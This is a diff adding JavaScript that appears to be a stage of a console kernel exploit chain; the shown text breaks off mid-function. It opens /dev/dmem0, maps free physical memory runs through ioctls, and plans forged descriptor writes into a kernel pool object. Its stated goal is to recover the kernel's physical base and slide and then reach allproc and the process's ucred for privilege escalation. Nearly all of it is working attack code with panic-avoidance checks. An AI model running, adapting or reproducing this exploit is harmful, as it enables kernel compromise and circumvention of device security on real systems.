@@ -1,0 +1,2891 @@
+(function(){
+
+  var r = {}, CKN = 0;
+  function CK(tag, detail){
+    CKN++;
+    if (typeof window.__jbLog === "function") {
+      try { window.__jbLog("AA" + CKN + "-" + tag, detail); } catch (ignored) { }
+    }
+  }
+
+  var e = libkernelBase.add32(off.k__error);
+  function E(){ var qq = callAddr(e); return p.read4(new int64(qq.lo, qq.hi))|0; }
+  function h32(v){ return "0x" + (v >>> 0).toString(16); }
+  function hx(hi,lo){ return "0x"+(hi>>>0).toString(16)+("00000000"+(lo>>>0).toString(16)).slice(-8); }
+  function veneerAt(rva){
+    var a = libkernelBase.add32(rva>>>0), v = p.read8(a);
+    if ((v.low & 0x00ffffff) !== 0xc0c748 || (v.hi >>> 24) !== 0x49) return null;
+    var num = ((v.low >>> 24) | ((v.hi & 0x00ffffff) << 8)) >>> 0;
+    var plain = p.read1(a.add32(12)) === 0x72 && p.read1(a.add32(13)) === 0x01
+             && p.read1(a.add32(14)) === 0xc3;
+    return { num: num, plain: plain, addr: a };
+  }
+  CK("BOOT", "fire AP starting, scanning veneers");
+  var WANT = { 5:null, 6:null, 20:null, 24:null, 54:null, 73:null, 477:null, 653:null, 654:null, 655:null,
+
+               3:null, 23:null, 25:null, 41:null, 96:null, 100:null, 188:null, 203:null, 204:null, 272:null };
+  for (var rva = 0x10000; rva < 0x80000; rva += 8) {
+    var vv = veneerAt(rva);
+    if (vv && vv.plain && WANT.hasOwnProperty(vv.num) && WANT[vv.num] === null) WANT[vv.num] = vv;
+  }
+  var need = [5,6,20,24,54,73,477,653,654,655], miss = [];
+  var OPT = [3,23,25,96,100,188,203,204,272], optHave = [], optLack = [];
+  for (var oi = 0; oi < OPT.length; oi++)
+    (WANT[OPT[oi]] ? optHave : optLack).push(OPT[oi]);
+  for (var i = 0; i < need.length; i++) if (!WANT[need[i]]) miss.push(need[i]);
+  CK("OPTIONAL", "optional veneers present [" + optHave.join(" ")
+     + "] absent [" + optLack.join(" ") + "]");
+  if (miss.length) { CK("FATAL", "missing veneers " + miss.join(","));
+    r.FATAL = "missing veneers: " + miss.join(","); return r; }
+  r.uid = callAddr(WANT[24].addr).i32|0;
+
+  var PATH = alloc(0x20); PATH.u8.fill(0);
+  var ps = "/dev/dmem0";
+  for (var k = 0; k < ps.length; k++) PATH.u8[k] = ps.charCodeAt(k);
+  var dfd = callAddr(WANT[5].addr, PATH.addr, 0, 0).i32|0;
+  r.dmem0_fd = dfd;
+  if (dfd < 0) { CK("FATAL", "open dmem0 errno " + E());
+    r.FATAL = "open /dev/dmem0"; return r; }
+
+  var Q = alloc(0x40);
+  function dq(sLo,sHi,eLo,eHi,al){
+    Q.u8.fill(0);
+    Q.dv.setUint32(0x00,sLo>>>0,true); Q.dv.setUint32(0x04,sHi>>>0,true);
+    Q.dv.setUint32(0x08,eLo>>>0,true); Q.dv.setUint32(0x0c,eHi>>>0,true);
+    Q.dv.setUint32(0x10,al>>>0,true);  Q.dv.setUint32(0x14,0,true);
+    var rc = callAddr(WANT[54].addr, dfd, 0xC0208016, Q.addr).i32|0;
+    if (rc !== 0) return { rc: rc, errno: E() };
+    var aLo=Q.dv.getUint32(0x00,true)>>>0, aHi=Q.dv.getUint32(0x04,true)>>>0;
+    var zLo=Q.dv.getUint32(0x18,true)>>>0, zHi=Q.dv.getUint32(0x1c,true)>>>0;
+    return { rc:0, paLo:aLo, paHi:aHi, pa:hx(aHi,aLo), sizeLo:zLo, sizeHi:zHi,
+             blk: (((aHi - 0x20) >>> 0) * 65536) + ((aLo >>> 16) >>> 0),
+             nblk: (((zHi >>> 0) * 65536) + ((zLo >>> 0) >>> 16)) >>> 0 };
+  }
+  function paOf(b){ return { lo: ((b & 0xFFFF) << 16) >>> 0, hi: (0x20 + (b >>> 16)) >>> 0 }; }
+  function jFree(J){
+    var a = paOf(J);
+    var z = dq(a.lo, a.hi, (a.lo + 0x10000) >>> 0, a.hi, 0x10000);
+    return (z.rc === 0) && (z.blk === J);
+  }
+
+  CK("MAP", "enumerating free dmem runs by bisection (largest-first ioctl)");
+  var runs = [], WL = [[0x000000, 0x040000]], guard = 0;
+  while (WL.length > 0 && guard < 300 && runs.length < 64) {
+    guard++;
+    var seg = WL.pop();
+    if (seg[1] - seg[0] < 1) continue;
+    var sA = paOf(seg[0]), eA = paOf(seg[1]);
+    var q0 = dq(sA.lo, sA.hi, eA.lo, eA.hi, 0x10000);
+    if (q0.rc !== 0 || q0.nblk === 0) continue;
+    if (q0.blk < seg[0] || (q0.blk + q0.nblk) > seg[1]) continue;
+    runs.push({ blk: h32(q0.blk), pa: q0.pa, nblk: q0.nblk, _lo: q0.blk });
+    WL.push([seg[0], q0.blk]);
+    WL.push([q0.blk + q0.nblk, seg[1]]);
+  }
+  runs.sort(function(a, b){ return a._lo - b._lo; });
+  r.E_map = { method: "bisection", ioctls: guard, n_runs: runs.length,
+    runs: runs, truncated: runs.length >= 64 || guard >= 300,
+    why: "0xC0208016 answers with the LARGEST free run in [start,end), so a "
+       + "forward walk hides every run below it" };
+  if (!runs.length) { CK("HALT", "no free dmem run");
+    callAddr(WANT[6].addr, dfd); r.HALTED = "no free dmem run"; return r; }
+  var R0 = parseInt(runs[0].blk, 16), RN = runs[0].nblk;
+  var _tot = 0, _big = 0;
+  for (var rt = 0; rt < runs.length; rt++) {
+    _tot += runs[rt].nblk;
+    if (runs[rt].nblk > _big) _big = runs[rt].nblk;
+  }
+  r.E_map.total_free = _tot; r.E_map.largest = _big;
+  CK("MAP-OK", runs.length + " runs, " + _tot + " blocks free, largest " + _big
+     + "; lowest " + h32(R0) + "+" + RN + " ("
+     + runs.map(function(x){ return x.blk + "+" + x.nblk; }).join(" ") + ")");
+
+  var RECON = true;
+
+  var PHYS0 = 0x5200000;
+  var SPACING = 0x10000;
+  var DESCSTEP = (SPACING / 0x10000) >>> 0;
+  var DESC0 = ((PHYS0 + 0x10000) >>> 16) >>> 0;
+  function _descOf(n){ return (DESC0 + n * DESCSTEP) >>> 0; }
+  function _physOf(n){ return PHYS0 + n * SPACING; }
+  var IDX_FB = 0x17BA;
+  function _ncnt(o){ var n = 0; for (var zz in o) n++; return n; }
+  var BIGVA = 0x8000000;
+  var RUNS = [];
+  for (var rr = 0; rr < runs.length; rr++)
+    RUNS.push({ lo: parseInt(runs[rr].blk, 16), n: runs[rr].nblk });
+  function rFree(b, n){
+    for (var rj = 0; rj < RUNS.length; rj++)
+      if (b >= RUNS[rj].lo && (b + n) <= (RUNS[rj].lo + RUNS[rj].n)) return true;
+    return false;
+  }
+
+  var GRUN = null, Q_LO = 0x41, Q_HI = 0x4B;
+  var _gq = dq(0x00000000, 0x26, 0x00000000, 0x50, 0x10000);
+  if (_gq.rc === 0) {
+    GRUN = { lo: _gq.blk, n: _gq.nblk, hi: (_gq.blk + _gq.nblk - 1) };
+    var _qh = (((GRUN.hi - 53) >>> 6) - 0x17BF);
+    var _ql = (((GRUN.lo - 1) >>> 6) - 0x17BF);
+    if (_ql > Q_LO) Q_LO = _ql;
+    Q_HI = (_qh > 0x7F) ? 0x7F : _qh;
+  }
+  r.E_gate_region = GRUN === null
+    ? { measured: false, why: "query at pa hi 0x26 failed, falling back to "
+        + "the historical 0x41..0x4B", errno: _gq.errno }
+    : { measured: true, first_free: h32(GRUN.lo), nblk: GRUN.n,
+        last_free: h32(GRUN.hi), mib: Math.floor(GRUN.n / 16),
+        Q_LO: h32(Q_LO), Q_HI: h32(Q_HI),
+        Jg_lo: h32(((0x17BF + Q_LO) * 64 + 1) >>> 0),
+        Jg_hi: h32(((0x17BF + Q_HI) * 64 + 53) >>> 0),
+        prime_window: h32(Q_LO * 64) + ".." + h32(Q_HI * 64 + 63),
+        note: "Jg = (0x17BF+q)*64 + bo + 1, bo in 0..52" };
+  CK("GATE-REGION", GRUN === null ? "NOT MEASURED, using 0x41..0x4b"
+     : ("free " + h32(GRUN.lo) + ".." + h32(GRUN.hi) + " (" + GRUN.n
+        + " blocks) => q " + h32(Q_LO) + ".." + h32(Q_HI)
+        + ", prime must be in " + h32(Q_LO * 64) + ".." + h32(Q_HI * 64 + 63)));
+  if (Q_HI < Q_LO) { CK("HALT", "gate region cannot host any q");
+    callAddr(WANT[6].addr, dfd);
+    r.HALTED = "gate region cannot host any q -- NOTHING fired"; return r; }
+  var NP = 1, IDX_CEIL = 0x17BF + Q_HI, IDX_FLOOR = 0x17BF + Q_LO;
+  var q = -1, Z = -1, ORD0 = -1;
+  var NEED = -1, NORD = -1, NFORGE_PLAN = -1, NDESC_PLAN = -1;
+  var KMIN_FORGE = -1, KMAX_FORGE = -1, _kmaxF = -1, FB_LOG2 = -1, DESC_FB = 0;
+  var _leaf0 = {}, _lv10 = {}, _lv20 = {}, NSWEEP = 0;
+
+  var SWEEP_PLANS = [[256, 0x10000, 0x5200000],
+                     [128, 0x10000, 0x5200000],
+                     [ 64, 0x10000, 0x5200000],
+                     [ 32, 0x10000, 0x5200000]];
+  var PLANTRY = [];
+  for (var cI = 0; cI < SWEEP_PLANS.length && Z < 0; cI++) {
+    NSWEEP   = SWEEP_PLANS[cI][0];
+    SPACING  = SWEEP_PLANS[cI][1];
+    PHYS0    = SWEEP_PLANS[cI][2];
+    DESCSTEP = (SPACING / 0x10000) >>> 0;
+    DESC0    = ((PHYS0 + 0x10000) >>> 16) >>> 0;
+    _leaf0 = {}; _lv10 = {}; _lv20 = {};
+  for (var _ai = 0; _ai < NSWEEP; _ai++) {
+    var _ad = _descOf(_ai), _ak = _ad >>> 6;
+    _leaf0[_ak + ":" + (_ad & 63)] = 1;
+    _lv10[(0x1000 + (_ak >>> 6)) + ":" + (_ak & 63)] = 1;
+    _lv20[(_ak >>> 6)] = 1;
+  }
+    _kmaxF = (_descOf(NSWEEP - 1) >>> 6);
+
+    FB_LOG2 = -1;
+  for (var _fb = 0; _fb < 31; _fb++) if ((1 << _fb) === NSWEEP) FB_LOG2 = _fb;
+    DESC_FB = FB_LOG2 < 0 ? 0
+              : ((0x10000000 | (IDX_FB << 6) | (32 + FB_LOG2)) >>> 0);
+  r.E_freeB = { idx: h32(IDX_FB), lands: "W+0x48 (freeB is its high dword, +0x4C)",
+    want_freeB: NSWEEP, log2: FB_LOG2, qword_bit: 32 + FB_LOG2,
+    desc: h32(DESC_FB), bit23_clear: (DESC_FB & 0x800000) === 0,
+    idx_roundtrip: ((DESC_FB >>> 6) & 0xFFFF) === IDX_FB,
+    state_live: (DESC_FB & 0x30000000) === 0x10000000,
+    source: "8262CBB0 arm 0x4010A802: out[0] = *(DWORD *)(pool+76)",
+    note: "NSWEEP must be a power of two so a single bit makes freeB exact" };
+
+    NFORGE_PLAN = _ncnt(_leaf0) + _ncnt(_lv10) + _ncnt(_lv20);
+    NDESC_PLAN = 48 + NFORGE_PLAN + 1;
+    KMIN_FORGE = DESC0 >>> 6;
+    KMAX_FORGE = _kmaxF;
+  r.E_aim = { mode: "RECON", spacing: h32(SPACING), n_sweep: NSWEEP,
+    phys0: h32(PHYS0), desc0: h32(DESC0),
+    span: h32(_physOf(0)) + " .. " + h32(_physOf(NSWEEP - 1)) + " ("
+        + Math.floor(_physOf(0) / 1048576) + ".."
+        + Math.floor(_physOf(NSWEEP - 1) / 1048576) + " MiB) at "
+        + (SPACING / 1024) + " KiB spacing",
+    desc0: h32(DESC0), desc_last: h32(_descOf(NSWEEP - 1)),
+    forged_k: "0x0.." + h32(KMAX_FORGE),
+    k_ceiling: "0xfff -- W object bound, = 16 GiB of physical reach",
+    n_leaf: _ncnt(_leaf0), n_lvl1: _ncnt(_lv10), n_lvl2: _ncnt(_lv20),
+    n_forge: NFORGE_PLAN, n_desc: NDESC_PLAN,
+    w_real_blocks: 1,
+    why: "the kernel image is 13.6 MiB of file-backed PT_LOAD mapped with 2 MiB "
+       + "superpages, so ANY 2 MiB-aligned page of it matches a known 16-byte "
+       + "prefix from kernel_1404.elf on disk. One hit gives the kernel's "
+       + "PHYSICAL base exactly (probe_phys - delta) and with it the slide -- "
+       + "after which allproc and our ucred are direct reads, with no search." };
+
+    NORD = NDESC_PLAN + 8;
+
+    NEED = NP * NORD + 1 + 25;
+
+    r.E_search = { runs_used: RUNS.length, need: NEED, tried: [], chosen: null };
+    for (var qc = Q_LO; qc <= Q_HI && Z < 0; qc++) {
+      if ((0x17BF + qc) > IDX_CEIL) break;
+      if ((0x17BF + qc) < IDX_FLOOR) continue;
+      for (var bo = 0; bo <= 52 && Z < 0; bo++) {
+        var zc = qc * 64 + bo;
+        if ((zc + 11) > (qc * 64 + 63)) break;
+        if (zc < R0) continue;
+        if (!rFree(zc, 12)) continue;
+
+        if (GRUN !== null) {
+          var _jgc = (((0x17BF + qc) * 64) + ((zc + 1) & 63)) >>> 0;
+          if (_jgc < GRUN.lo || _jgc > GRUN.hi) continue;
+        }
+
+        var PW_LO = Q_LO * 64, PW_HI = Q_HI * 64 + 63;
+        var candRaw = [];
+        for (var cr0 = 0; cr0 < RUNS.length; cr0++) {
+          candRaw.push(RUNS[cr0].lo);
+          if (RUNS[cr0].n > NEED) candRaw.push(RUNS[cr0].lo + RUNS[cr0].n - NEED);
+        }
+        candRaw.push(qc * 64 + 64);
+        var cand = [], candLate = [];
+        for (var cr1 = 0; cr1 < candRaw.length; cr1++) {
+          var cv = candRaw[cr1];
+          if (cv < 0) continue;
+          var cvs = (cv < R0) ? R0 : cv;
+          if ((cvs + NEED) <= PW_LO || cvs > PW_HI) cand.push(cv);
+          else candLate.push(cv);
+        }
+        for (var cr2 = 0; cr2 < candLate.length; cr2++) cand.push(candLate[cr2]);
+        for (var ci = 0; ci < cand.length && Z < 0; ci++) {
+          var o0c = cand[ci];
+          if (o0c < 0) continue;
+          if (o0c < R0) o0c = R0;
+          if (!((o0c + NEED) <= zc || o0c > (zc + 11))) continue;
+          if (!rFree(o0c, NEED)) continue;
+          r.E_search.chosen = { q: h32(qc), Z: h32(zc), bit_off: bo,
+            ORD0: h32(o0c), Vord_end: h32(o0c + NORD - 1),
+            Jw: h32(o0c + NORD), prime_bit: (zc + 9) & 63, oob_bit: (zc + 1) & 63,
+            from: ((o0c + NEED) <= PW_LO || o0c > PW_HI)
+                  ? ("outside the prime window (cand " + ci + ")")
+                  : ("INSIDE the prime window (cand " + ci + ") -- no other fit"),
+            spares_prime_window: ((o0c + NEED) <= PW_LO || o0c > PW_HI) };
+          q = qc; Z = zc; ORD0 = o0c;
+        }
+        if (Z < 0) r.E_search.tried.push(h32(zc));
+      }
+    }
+    PLANTRY.push({ nsweep: NSWEEP, spacing: h32(SPACING),
+      spacing_mib: SPACING / 1048576, descstep: DESCSTEP,
+      need: NEED, nord: NORD, ndesc: NDESC_PLAN, kmax: KMAX_FORGE,
+      leaf: _ncnt(_leaf0), lvl1: _ncnt(_lv10), lvl2: _ncnt(_lv20),
+      phys0: h32(PHYS0),
+      band_mib: Math.floor(_physOf(0) / 1048576) + ".."
+                + Math.floor(_physOf(NSWEEP - 1) / 1048576),
+      span_mib: Math.floor((_physOf(NSWEEP - 1) - _physOf(0)) / 1048576),
+      fits: Z >= 0 });
+  }
+  r.E_plan_tries = PLANTRY;
+
+  var liveOK = Z >= 0;
+  if (liveOK) for (var fz = 0; fz < 12 && liveOK; fz++)
+    if (!jFree(Z + fz)) liveOK = false;
+  r.E_live_prime_free = liveOK;
+  if (liveOK) for (var fo = 0; fo < NEED && liveOK; fo++)
+    if (!jFree(ORD0 + fo)) liveOK = false;
+  r.E_live_free_confirm = liveOK;
+  if (!liveOK) { q = -1; Z = -1; ORD0 = -1; }
+  var idxA = Z < 0 ? -1 : (0x17BF + q) >>> 0;
+
+  r.E_gate_search = { base: null, n_tried: 0, tried: [], chosen: null };
+  if (Z >= 0) {
+    var Zbase = q * 64, boNow = Z - Zbase, okGate = false;
+    r.E_gate_search.base = { q: h32(q), idxA: h32(idxA), bo: boNow,
+      Jgate: h32((idxA * 64 + ((Z + 1) & 63)) >>> 0) };
+    for (var gb = boNow; gb <= 52 && !okGate; gb++) {
+      var zc2 = Zbase + gb;
+      if ((zc2 + 11) > (Zbase + 63)) break;
+      if (zc2 < R0) continue;
+      if (((zc2 + 9) & 63) <= ((zc2 + 7) & 63)) continue;
+      if (!((ORD0 + NEED) <= zc2 || ORD0 > (zc2 + 11))) continue;
+      if (!rFree(zc2, 12)) continue;
+      var jg2 = (idxA * 64 + ((zc2 + 1) & 63)) >>> 0;
+      if (GRUN !== null && (jg2 < GRUN.lo || jg2 > GRUN.hi)) continue;
+      var gf2 = jFree(jg2);
+      r.E_gate_search.n_tried++;
+      if (r.E_gate_search.tried.length < 64)
+        r.E_gate_search.tried.push({ bo: gb, Z: h32(zc2), Jgate: h32(jg2),
+                                     free: gf2 });
+      if (!gf2) continue;
+      var pf2 = true;
+      for (var fz2 = 0; fz2 < 12 && pf2; fz2++) if (!jFree(zc2 + fz2)) pf2 = false;
+      if (!pf2) continue;
+      Z = zc2; okGate = true;
+      r.E_gate_search.chosen = { bo: gb, Z: h32(zc2), Jgate: h32(jg2),
+        Hgate: hx(paOf(jg2).hi, paOf(jg2).lo),
+        oob_bit: (zc2 + 1) & 63, prime_bit: (zc2 + 9) & 63,
+        moved_by: gb - boNow };
+    }
+    if (!okGate) {
+      r.E_gate_search.verdict = "no bit offset in leaf qword " + h32(q)
+        + " has BOTH 12 free prime blocks and a free gate block; this boot's "
+        + "DMEM map cannot arm the gate -- reboot needed";
+      q = -1; Z = -1; ORD0 = -1; idxA = -1;
+    }
+  }
+
+  var IDX_W = 0x17BB, BIT_W = 0x3F;
+  var ST_LIVE = 0x10000000;
+  var DESC_W = (ST_LIVE | (IDX_W << 6) | BIT_W) >>> 0;
+
+  var PR = [];
+  if (Z >= 0) for (var pi0 = 0; pi0 < NP; pi0++) {
+    var kb = Z + pi0 * 3, m1 = kb + 1;
+    var Jg = (idxA * 64 + (m1 & 63)) >>> 0, b0 = ORD0 + pi0 * NORD;
+    var ex = [];
+    for (var xk = 0; xk < 8; xk++) ex.push(h32((0x1F000000 | (b0 + xk)) >>> 0));
+    PR.push({ pair: pi0 + 1, close_order: (pi0 % 2 === 0) ? "forward" : "reverse",
+      Apager: h32(kb), M1: h32(m1), M1bit: h32(m1 & 63),
+      Vprime: h32(Z + 9 + pi0), Vprimebit: h32((Z + 9 + pi0) & 63),
+      Vord: h32(b0) + ".." + h32(b0 + NORD - 1),
+      Jw: h32(b0 + NORD), _Jw: b0 + NORD,
+      Jgate: h32(Jg), Hgate: hx(paOf(Jg).hi, paOf(Jg).lo),
+      _Jgate: Jg, _kb: kb, _Vprime: Z + 9 + pi0, _b0: b0, expect_array: ex,
+      Hgate_free: jFree(Jg) });
+  }
+  var gFree = 0;
+  for (var uj = 0; uj < PR.length; uj++) if (PR[uj].Hgate_free) gFree++;
+
+  var WMAP_TRY = [(NSWEEP + 1216) * 0x10000,
+                  (NSWEEP +  512) * 0x10000,
+                  (NSWEEP +  128) * 0x10000,
+                  (NSWEEP +   16) * 0x10000,
+                   NSWEEP         * 0x10000];
+  var WMAPLEN = WMAP_TRY[0];
+
+  r.E_plan = {
+    free_runs: runs, R0: h32(R0), run_blocks: RN,
+    q: Z < 0 ? null : h32(q), Z: Z < 0 ? null : h32(Z),
+    idxA: Z < 0 ? null : h32(idxA),
+    q_window: h32(Q_LO) + ".." + h32(Q_HI) + " (derived: idxA>>6 == 0x60 keeps "
+              + "the gate's lvl1 at A+0x10578, and q>>6 == 1 keeps V's bitmap-A "
+              + "lvl1 at qword 0x1001 bit 1 -- both as in every proven fire)",
+    search: r.E_search, live_free_confirmed: r.E_live_free_confirm,
+    NEED_blocks: NEED,
+    ORD0: Z < 0 ? null : h32(ORD0),
+    gate_lands: Z < 0 ? null : ("A+0x" + (0x8278 + idxA*8).toString(16)
+              + " -> V+0x" + (0x8278 + idxA*8 - 0x14000).toString(16)
+              + "  (want 0x" + (0x70 + q*8).toString(16) + ")"),
+    triple: { desc: h32(DESC_W), idx: h32(IDX_W), bit: h32(BIT_W),
+      lands: "V+0x" + (0x8278 + IDX_W*8).toString(16)
+           + " == (V+0x14000)+0x" + (0x8278 + IDX_W*8 - 0x14000).toString(16)
+           + " = W+0x50, bit 63 = bit 31 of W's activeB",
+      bit23_clear: (DESC_W & 0x800000) === 0,
+      idx_fits_16bit: ((DESC_W >>> 6) & 0xFFFF) === IDX_W,
+      destructor_ignores_activeB: "82627dea reads only pool+0x48 and pool+0x4C" },
+    pairs: PR, gates_free: gFree + "/" + NP,
+    f1_window:      Z >= 0,
+    f2_island:      Z >= 0 && idxA <= IDX_CEIL && idxA >= IDX_FLOOR,
+    f2_gate_lvl1_path: Z >= 0 && (idxA >>> 6) === 0x60,
+    f2_vtree_path:     Z >= 0 && (q >>> 6) === 1,
+    f2_path_detail: Z < 0 ? null
+      : ("gate lvl1 -> A+0x" + (0x8278 + (0x1000 + (idxA >>> 6)) * 8).toString(16)
+         + ", gate lvl2 -> A+0x" + (0x8278 + 0x1040 * 8).toString(16)
+         + ", V bitmap-A lvl1 qword 0x" + (0x1000 + (q >>> 6)).toString(16)
+         + " bit " + (q & 63)),
+    f3_qword:       Z >= 0 && ((Z + 11) >>> 6) === q,
+    f4_above_run:   Z >= 0 && Z >= R0,
+    f5_prime_hi:    Z >= 0 && ((Z + 9) & 63) > ((Z + 7) & 63),
+    f6_gate_lands:  Z >= 0 && (0x8278 + idxA*8 - 0x14000) === (0x70 + q*8),
+    f7_any_gate:    gFree > 0,
+
+    f13_leaf_in_obj:  (0x8278 + KMAX_FORGE * 8) < 0x10480,
+    f13_lvl1_in_obj:  (0x10278 + (KMAX_FORGE >>> 6) * 8) < 0x10480,
+    f13_lvl2_bit_ok:  (KMAX_FORGE >>> 6) <= 63,
+    f13_detail:       "forged k 0x0.." + h32(KMAX_FORGE)
+                      + "; leaf write W+0x" + (0x8278 + KMAX_FORGE * 8).toString(16)
+                      + ", lvl1 W+0x" + (0x10278 + (KMAX_FORGE >>> 6) * 8).toString(16)
+                      + ", lvl2 bit " + (KMAX_FORGE >>> 6)
+                      + " -- all must stay inside W's 0x10480 object",
+    f13_kmax:         true,
+    f16_freeB_pow2:   FB_LOG2 >= 0,
+    f16_freeB_desc:   DESC_FB !== 0 && (DESC_FB & 0x800000) === 0
+                      && ((DESC_FB >>> 6) & 0xFFFF) === IDX_FB
+                      && (DESC_FB & 0x30000000) === 0x10000000,
+    f16_freeB_lands:  (0x8278 + IDX_FB * 8 - 0x14000) === 0x48,
+    f16_detail:       "desc " + h32(DESC_FB) + " -> idx " + h32(IDX_FB)
+                      + " -> W+0x48 bit " + (32 + FB_LOG2)
+                      + " = freeB bit " + FB_LOG2 + " => freeB = " + NSWEEP,
+    f14_desc_fits:  NORD >= NDESC_PLAN,
+    f15_sweep_fits: WMAPLEN >= NSWEEP * 0x10000,
+    f15_vmap_fits:  (NORD * 0x10000) <= BIGVA,
+    f15_detail:     "W mmap len 0x" + WMAPLEN.toString(16)
+                    + " must cover sweep len 0x" + (NSWEEP * 0x10000).toString(16)
+                    + "; V's 654 len 0x" + (NORD * 0x10000).toString(16)
+                    + " must fit BIG 0x" + BIGVA.toString(16),
+    f8_triple_math: (0x8278 + IDX_W*8 - 0x14000) === 0x50,
+    f9_triple_desc: ((DESC_W >>> 6) & 0xFFFF) === IDX_W && (DESC_W & 63) === BIT_W
+                    && (DESC_W & 0x800000) === 0,
+    f11_state_live: (DESC_W & 0x30000000) === 0x10000000,
+    f12_state_not_panic: (DESC_W & 0x30000000) !== 0x20000000
+                      && (DESC_W & 0x30000000) !== 0x30000000,
+    f10_prop_safe:  (0x8278 + 0x1040*8) < 0x10480
+  };
+  var okA = r.E_plan.f1_window && r.E_plan.f2_island && r.E_plan.f3_qword
+         && r.E_plan.f2_gate_lvl1_path && r.E_plan.f2_vtree_path
+         && r.E_plan.f4_above_run && r.E_plan.f5_prime_hi && r.E_plan.f6_gate_lands
+         && r.E_plan.f7_any_gate && r.E_plan.f8_triple_math && r.E_plan.f9_triple_desc
+         && r.E_plan.f13_leaf_in_obj && r.E_plan.f13_lvl1_in_obj
+         && r.E_plan.f13_lvl2_bit_ok
+         && r.E_plan.f14_desc_fits && r.E_plan.f15_sweep_fits
+         && r.E_plan.f15_vmap_fits
+         && r.E_plan.f16_freeB_pow2 && r.E_plan.f16_freeB_desc
+         && r.E_plan.f16_freeB_lands
+         && r.E_plan.f11_state_live && r.E_plan.f12_state_not_panic
+         && r.E_plan.f10_prop_safe;
+  r.E_all_assertions = okA;
+  if (!okA) { CK("HALT", "assertion failed, nothing fired, R0=" + h32(R0));
+    callAddr(WANT[6].addr, dfd);
+    r.HALTED = "assertion failed -- NOTHING fired, no pool opened"; return r; }
+  CK("PLAN-OK", "q=" + h32(q) + " Z=" + h32(Z) + " idxA=" + h32(idxA)
+     + " ORD0=" + h32(ORD0) + " gates " + gFree + "/" + NP);
+
+  var CNT = alloc(0x20);
+  function cnt(fd){
+    CNT.u8.fill(0xAA);
+    var rc = callAddr(WANT[54].addr, fd, 0x4010A802, CNT.addr).i32|0;
+    if (rc !== 0) return "ERR rc="+rc+" errno="+E();
+    return [CNT.dv.getUint32(0x00,true)>>>0, CNT.dv.getUint32(0x04,true)>>>0,
+            CNT.dv.getUint32(0x08,true)>>>0, CNT.dv.getUint32(0x0c,true)>>>0]
+           .map(h32).join(",");
+  }
+  var REC = alloc(0x40);
+  function imp(fd, blk, nb){
+    var qa = paOf(blk), bytes = (nb * 0x10000) >>> 0;
+    var uLo = (qa.lo + bytes) >>> 0, uHi = (uLo < qa.lo) ? (qa.hi + 1) >>> 0 : qa.hi;
+    REC.u8.fill(0);
+    REC.dv.setUint32(0x00, bytes, true); REC.dv.setUint32(0x04, 0, true);
+    REC.dv.setUint32(0x08, qa.lo, true); REC.dv.setUint32(0x0c, qa.hi, true);
+    REC.dv.setUint32(0x10, uLo, true);   REC.dv.setUint32(0x14, uHi, true);
+    REC.dv.setUint32(0x18, 0, true);     REC.dv.setUint32(0x1c, 0, true);
+    var rc = callAddr(WANT[54].addr, fd, 0xC020A801, REC.addr).i32|0;
+    return { rc: rc, errno: rc ? E() : 0, req: hx(qa.hi, qa.lo),
+             got: hx(REC.dv.getUint32(0x0c,true), REC.dv.getUint32(0x08,true)) };
+  }
+
+  var BIG = BIGVA, PROT = 0x33, SHR = 1;
+  function mp(fd, len){
+    var m = callAddr(WANT[477].addr, 0, len, PROT, SHR, fd, 0);
+    if ((m.lo|0) === -1) return { ok:false, errno:E() };
+    return { ok:true, va:new int64(m.lo, m.hi), raw:hx(m.hi, m.lo) };
+  }
+
+  var BIG_TRY = [0x8000000, 0x6000000, 0x5000000, 0x4000000,
+                 0x3000000, 0x2000000, 0x1800000, 0x1400000,
+                 0x1000000, 0x800000, 0x400000, 0x200000, 0x100000];
+
+  var SMALL_TRY = [0x200000, 0x400000, 0x800000, 0x1000000, 0x2000000];
+  function mpS(fd, tag){
+    var out = { ladder: [], ok: false, floor: "0x20000" };
+    for (var si = 0; si < SMALL_TRY.length; si++) {
+      var sn = SMALL_TRY[si], t = mp(fd, sn);
+      out.ladder.push(h32(sn) + (t.ok ? ":ok" : (":errno" + t.errno)));
+      if (t.ok) { out.ok = true; out.va = t.va; out.raw = t.raw;
+                  out.len = sn; break; }
+    }
+    if (!out.ok) out.errno = E();
+    CK("MMAP-SMALL", tag + " ascending  " + out.ladder.join(" ")
+       + (out.ok ? ("  => len " + h32(out.len) + " at " + out.raw)
+                 : "  => ALL RUNGS REFUSED"));
+    return out;
+  }
+  function mpL(fd, floor, tag){
+    var out = { ladder: [], floor: h32(floor), ok: false };
+
+    for (var li = BIG_TRY.length - 1; li >= 0; li--) {
+      var ln = BIG_TRY[li];
+      if (ln < floor) continue;
+      var t = mp(fd, ln);
+      out.ladder.push(h32(ln) + (t.ok ? ":ok" : (":errno" + t.errno)));
+      if (t.ok) { out.ok = true; out.va = t.va; out.raw = t.raw;
+                  out.len = ln; break; }
+    }
+    if (!out.ok) out.errno = E();
+    CK("MMAP-LADDER", tag + " floor " + out.floor + "  "
+       + out.ladder.join(" ") + (out.ok ? ("  => len " + h32(out.len)
+       + " at " + out.raw) : "  => ALL RUNGS REFUSED"));
+    return out;
+  }
+  function dws(va, n){
+    var o = [];
+    for (var dd = 0; dd < n; dd++) o.push(h32(p.read4(va.add32(dd*4))));
+    return o;
+  }
+  function sum0(cs){ var z = ("" + cs).split(",");
+    return z.length === 4 && ((parseInt(z[0],16)|0) + (parseInt(z[1],16)|0)) === 0; }
+
+  var pools = [], keep = [], out = {}, srLeft = [];
+  function srNote(f){ if (srLeft.indexOf(f) < 0) srLeft.push(f); }
+
+  var sr = { ran: false, recs: [], done: {}, VERDICT: "NOT-RUN", SAFE: false };
+  var srEV = null;
+  var srEvict = function () {
+    if (!srEV) srEV = alloc(8 * 1024 * 1024);
+    var u8 = srEV.u8, acc = 0;
+    for (var q1 = 0; q1 < u8.length; q1 += 64) acc += u8[q1];
+    for (var q2 = 0; q2 < u8.length; q2 += 64) u8[q2] = 1;
+    return acc;
+  };
+
+  var srCR3 = -1;
+  function srIdx(hi, lo, sh) {
+    if (sh >= 32) return (hi >>> (sh - 32)) & 0x1ff;
+    return (((lo >>> sh) | (hi << (32 - sh))) >>> 0) & 0x1ff;
+  }
+  function srWalk(MAPPf, QWf, hi, lo, tag) {
+    var o = { path: [] };
+    if (srCR3 < 0) { o.err = "CR3 was never derived"; return o; }
+    var tbl = srCR3, SH = [39, 30, 21, 12];
+    for (var L = 0; L < 4; L++) {
+      var idx = srIdx(hi, lo, SH[L]);
+      var mm = MAPPf(tbl + idx * 8, tag + "t" + L);
+      if (!mm.ok) { o.err = "level " + L + " table page: " + mm.err; return o; }
+      p.read4(mm.va.add32(0x800));
